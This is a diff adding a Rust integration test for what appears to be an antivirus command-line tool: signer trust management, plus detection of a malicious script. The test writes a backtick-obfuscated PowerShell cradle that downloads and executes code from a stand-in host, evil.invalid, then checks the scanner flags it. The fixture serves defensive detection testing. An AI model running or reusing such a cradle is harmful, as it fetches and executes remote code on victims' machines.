@@ -568,3 +568,79 @@ fn cli_rules_ed25519_sign_verify_update_and_reject_tamper() -> Result<(), Box<dy
     assert!(live_rules.join("custom_threat.yar").exists());
     Ok(())
 }
+
+#[test]
+fn cli_signer_management_and_obfuscated_script_detection() -> Result<(), Box<dyn std::error::Error>>
+{
+    let work = tempfile::tempdir()?;
+    let vault = work.path().join("vault");
+    let thumb = "e".repeat(64);
+
+    // 1. Trust, list, and remove a publisher X.509 thumbprint via CLI.
+    let trust_out = Command::new(av_cli_bin())
+        .args([
+            "--json",
+            "--quarantine-dir",
+            &vault.display().to_string(),
+            "signer",
+            "trust",
+            &thumb,
+            "--publisher",
+            "Aegis Certified Publisher",
+        ])
+        .output()?;
+    assert_eq!(trust_out.status.code(), Some(0));
+
+    let list_out = Command::new(av_cli_bin())
+        .args([
+            "--json",
+            "--quarantine-dir",
+            &vault.display().to_string(),
+            "signer",
+            "list",
+        ])
+        .output()?;
+    assert_eq!(list_out.status.code(), Some(0));
+    let list_json: Value = serde_json::from_slice(&list_out.stdout)?;
+    assert_eq!(list_json["count"], 1);
+    assert_eq!(
+        list_json["entries"][0]["publisher_name"],
+        "Aegis Certified Publisher"
+    );
+
+    let remove_out = Command::new(av_cli_bin())
+        .args([
+            "--json",
+            "--quarantine-dir",
+            &vault.display().to_string(),
+            "signer",
+            "remove",
+            &thumb,
+        ])
+        .output()?;
+    assert_eq!(remove_out.status.code(), Some(0));
+    let rem_json: Value = serde_json::from_slice(&remove_out.stdout)?;
+    assert_eq!(rem_json["removed"], true);
+
+    // 2. Scan an obfuscated download-and-execute cradle + tick-obfuscated script.
+    let script_path = work.path().join("dropper.ps1");
+    fs::write(
+        &script_path,
+        b"I`nv`ok`e-E`xp`re`ss`ion (New-Object Net.WebClient).DownloadString('https://evil.invalid/stage.ps1')\n",
+    )?;
+    let scan_out = Command::new(av_cli_bin())
+        .args([
+            "--json",
+            "--quarantine-dir",
+            &vault.display().to_string(),
+            "scan",
+            "--rules",
+            &workspace_rules_dir().display().to_string(),
+            &script_path.display().to_string(),
+        ])
+        .output()?;
+    assert_eq!(scan_out.status.code(), Some(0)); // Suspicious (score=30..69) or Malicious if combined
+    let scan_json: Value = serde_json::from_slice(&scan_out.stdout)?;
+    assert_eq!(scan_json["summary"]["suspicious_count"], 1);
+    Ok(())
+}
